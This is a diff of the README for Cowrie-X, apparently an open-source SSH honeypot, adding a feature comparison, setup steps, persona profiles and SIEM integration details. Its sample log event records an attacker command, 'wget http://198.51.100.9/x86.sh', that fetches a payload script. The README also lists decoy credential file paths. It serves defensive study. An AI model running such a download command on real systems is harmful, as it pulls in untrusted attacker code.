@@ -6,14 +6,28 @@
   <img src="https://img.shields.io/badge/python-3.11%2B-3776AB?style=for-the-badge&logo=python&logoColor=white" alt="Python 3.11+" />
   <img src="https://img.shields.io/badge/license-MIT-10B981?style=for-the-badge" alt="MIT License" />
   <img src="https://img.shields.io/badge/protocol-AsyncSSH%20%2B%20SFTP-0EA5E9?style=for-the-badge" alt="AsyncSSH + SFTP" />
-  <img src="https://img.shields.io/badge/telemetry-JSONL%20%7C%20Wazuh%20%7C%20ELK%20%7C%20Splunk-6366F1?style=for-the-badge" alt="SIEM Ready" />
+  <img src="https://img.shields.io/badge/SIEM-Wazuh%20%7C%20ELK%20%7C%20Splunk-6366F1?style=for-the-badge" alt="SIEM Ready" />
 </p>
 
-# Cowrie-X
+<p align="center">
+  <a href="#live-demo">Live Demo</a> &bull;
+  <a href="#why-cowrie-x">Comparison</a> &bull;
+  <a href="#quick-start">Quick Start</a> &bull;
+  <a href="#optional-api-key-llm">Hybrid LLM</a> &bull;
+  <a href="#siem-integrations">SIEM Packs</a>
+</p>
 
-A lightweight, standalone, next-generation **AsyncSSH honeypot** inspired by Cowrie's interaction model, built from the ground up with native **HASSH client fingerprinting**, **homoglyph-normalized MITRE ATT&CK mapping**, **IsolationForest anomaly detection**, **evidence-based session risk scoring**, **SFTP payload quarantine**, and an optional **API-key hybrid LLM Virtual File System (VFS)**.
+---
+
+**Cowrie-X** is a lightweight, standalone, next-generation **AsyncSSH honeypot** inspired by Cowrie's interaction model, built from the ground up with native **HASSH client fingerprinting**, **homoglyph-normalized MITRE ATT&CK mapping**, **IsolationForest anomaly detection**, **evidence-based session risk scoring (0-100)**, **SFTP payload quarantine**, and an optional **API-key hybrid LLM Virtual File System (VFS)**.
 
 > **Note:** Cowrie-X is an independent open-source clean-room Python honeypot and is not affiliated with the upstream Cowrie project.
+
+## Live Demo
+
+<p align="center">
+  <img src="assets/cowrie-x-demo.gif" alt="Cowrie-X Live Terminal Demo" width="96%" />
+</p>
 
 ## Architecture
 
@@ -30,41 +44,43 @@ flowchart LR
     H --> I["CLI stats & asciinema replay / Wazuh / ELK / Splunk"]
 ```
 
-## Key Features
+## Why Cowrie-X?
 
-- **Zero-Dependency Local Execution:** Runs as a single async Python process or single Docker container with **JSONL structured logs** and **TTY session recordings** out of the box (no required database, Redis, or web dashboard).
-- **HASSH Client Identity Fingerprinting:** Parses clear-text `SSH_MSG_KEXINIT` algorithm lists into 32-character MD5 fingerprints matched against 33 known SSH client and botnet signatures (with optional automatic drop mode).
-- **Realistic Anti-Fingerprinting Controls:** Rejects the first password attempt by default (`auth_accept_after: 2`), applies a realistic `80 ms` interactive banner delay, and enforces per-IP rate limits (`30/IP/min`).
-- **Hybrid Deceptive VFS + Optional API-Key LLM Fallback:** Fast in-memory Linux VFS with 8 canary honey-tokens (`.aws/credentials`, `.ssh/id_rsa`, `prod_backup_credentials.txt`, `.env`, etc.) plus optional API-key LLM fallback (OpenAI, DeepSeek, Gemini, Groq, Anthropic, or custom OpenAI-compatible endpoints) with an 8-second timeout and hourly call budget.
-- **SFTP Binary Upload Quarantine & Download URL Capture:** Safely intercepts `wget`/`curl`/`tftp` payload URLs and quarantines SFTP-uploaded attacker files by SHA256 under `var/lib/cowrie-x/downloads/` without ever executing them.
-- **Optional HTTP & DNS Deception Traps:** Zero-dependency opt-in HTTP (`/.env`, `/wp-login.php`) and UDP DNS decoy listeners (`protocols.http` / `protocols.dns`, disabled by default).
-- **MITRE ATT&CK + 61-Entry Homoglyph Normalization:** Normalizes Unicode lookalikes before matching 27 command patterns across 22 MITRE ATT&CK techniques.
-- **Evidence-Based Session Risk Scoring (0-100) + IsolationForest ML:** Scores each MITRE technique once per session to avoid false-positive noise inflation, paired with a persistent 16-feature `IsolationForest` anomaly detector.
-- **Pluggable Alert Outputs & SIEM Ready:** JSONL (`cowriex` or `cowrie`-compatible format), Console, optional HTTP Webhook (Slack/Discord/SIEM), optional UDP Syslog, and ready-to-use Wazuh SIEM rules under `integrations/wazuh/`.
+| Capability | Cowrie-X | Classic Cowrie | Basic SSH Honeypot |
+| --- | :---: | :---: | :---: |
+| Async Python 3.11+ (`asyncssh`) | Yes | Twisted | Varies |
+| Native HASSH + 33-signature DNA & Drop Mode | Built-in | Log only | No |
+| 61-Entry Homoglyph-Normalized MITRE ATT&CK | Built-in (22 TTPs) | External | No |
+| Persistent IsolationForest ML Anomaly Score | Built-in (16 features) | No | No |
+| Evidence-Based Session Risk Scoring (0-100) | Built-in | No | No |
+| SFTP Binary Upload SHA256 Quarantine | Built-in | Yes | No |
+| Hybrid API-Key LLM VFS Fallback (8s timeout) | Optional (`LLM_API_KEY`) | Experimental | No |
+| Cowrie-Compatible JSONL + Wazuh / ELK / Splunk | Built-in | Native | Partial |
+| Zero-Dependency CLI `stats` + `asciinema` Export | Built-in | Separate `playlog` | No |
 
 ## Quick Start
 
-### Local Python (3.11+)
+### 1. Local Python (3.11+)
 
 ```bash
-git clone <your-repo-url>
+git clone https://github.com/<your-username>/cowrie-x.git
 cd cowrie-x
 pip install -e .
 cowrie-x run
 ```
 
-By default, Cowrie-X:
+Out of the box, Cowrie-X:
 1. Auto-generates an Ed25519 SSH host key at `var/lib/cowrie-x/ssh_host_ed25519_key`.
-2. Listens for SSH connections on `0.0.0.0:2222`.
-3. Writes structured JSONL events to `var/log/cowrie-x/events.jsonl` and TTY logs to `var/log/cowrie-x/tty/`.
+2. Listens on `0.0.0.0:2222` (SSH + SFTP) with zero external databases required.
+3. Writes structured JSONL logs to `var/log/cowrie-x/events.jsonl`, TTY recordings to `var/log/cowrie-x/tty/`, and quarantined SFTP uploads to `var/lib/cowrie-x/downloads/<sha256>`.
 
-### Docker
+### 2. Docker
 
 ```bash
 docker compose up -d
 ```
 
-### CLI Commands
+### 3. CLI Commands
 
 ```bash
 cowrie-x run -c configs/cowrie-x.yaml                      # Start SSH honeypot
@@ -75,6 +91,72 @@ cowrie-x replay var/log/cowrie-x/tty/<id>/tty.log --timed  # Timed terminal repl
 cowrie-x replay var/log/cowrie-x/tty/<id>/tty.log --asciinema session.cast
 cowrie-x version                                           # Show version
 ```
+
+## Persona Profiles
+
+| Profile | Path | Persona |
+| --- | --- | --- |
+| **Ubuntu Cloud** | `configs/profiles/ubuntu-cloud.yaml` | `OpenSSH_9.6p1` / `Ubuntu 24.04.1 LTS` (`prod-web-01`) |
+| **Alpine Container** | `configs/profiles/alpine-container.yaml` | `OpenSSH_9.3` / `Alpine Linux v3.18` (`k8s-worker-04`) |
+| **IoT Edge Router** | `configs/profiles/iot-router.yaml` | `dropbear_2022.83` / `OpenWrt 23.05.3` (`gw-edge-01`) |
+
+## Optional API-Key LLM
+
+Cowrie-X works with **zero API keys** using its fast local command registry and deterministic VFS. To enable dynamic AI shell responses for unfamiliar commands, install the `llm` extra and provide any API key (OpenAI, DeepSeek, Gemini, Groq, Anthropic, or any OpenAI-compatible endpoint):
+
+```bash
+pip install -e ".[llm]"
+export LLM_PROVIDER="openai"
+export LLM_MODEL="openai/gpt-4o-mini"
+export LLM_API_KEY="sk-..."
+cowrie-x run
+```
+
+## Sample Enriched JSONL Event
+
+<details>
+<summary>Click to view a sample <code>cowriex.command.input</code> event</summary>
+
+```json
+{
+  "timestamp": "2026-12-21T05:14:22.418201+00:00",
+  "eventid": "cowriex.command.input",
+  "session": "a7f3c912",
+  "src_ip": "185.220.101.42",
+  "src_port": 51904,
+  "username": "root",
+  "hassh": "0aa516aa4b28cae900741cb9578e527e",
+  "client_version": "SSH-2.0-OpenSSH_8.9",
+  "input": "wget http://198.51.100.9/x86.sh",
+  "mitre_techniques": ["T1105"],
+  "risk_score": 95,
+  "should_alert": true,
+  "anomaly": { "anomaly_score": 0.87, "is_anomaly": true }
+}
+```
+
+</details>
+
+## SIEM Integrations
+
+Set `output.format: "cowrie"` in `configs/cowrie-x.yaml` for drop-in compatibility with existing Cowrie parsers, or use the included packs:
+
+| Platform | Pack Location | Included |
+| --- | --- | --- |
+| **Wazuh** | `integrations/wazuh/` | `cowriex_rules.xml` (7 detection rules with MITRE IDs) + setup guide |
+| **ELK / OpenSearch** | `integrations/elk/` | `cowriex-index-template.json` typed ECS-friendly mappings |
+| **Splunk** | `integrations/splunk/` | `props.conf` JSON timestamping & field aliases |
+
+## Development & Security
+
+```bash
+pip install -e ".[dev]"
+pytest -v
+ruff check src tests
+bandit -q -r src/cowriex -lll
+```
+
+See [CONTRIBUTING.md](CONTRIBUTING.md) and [SECURITY.md](SECURITY.md) for guidelines and responsible disclosure.
 
 ## License
 
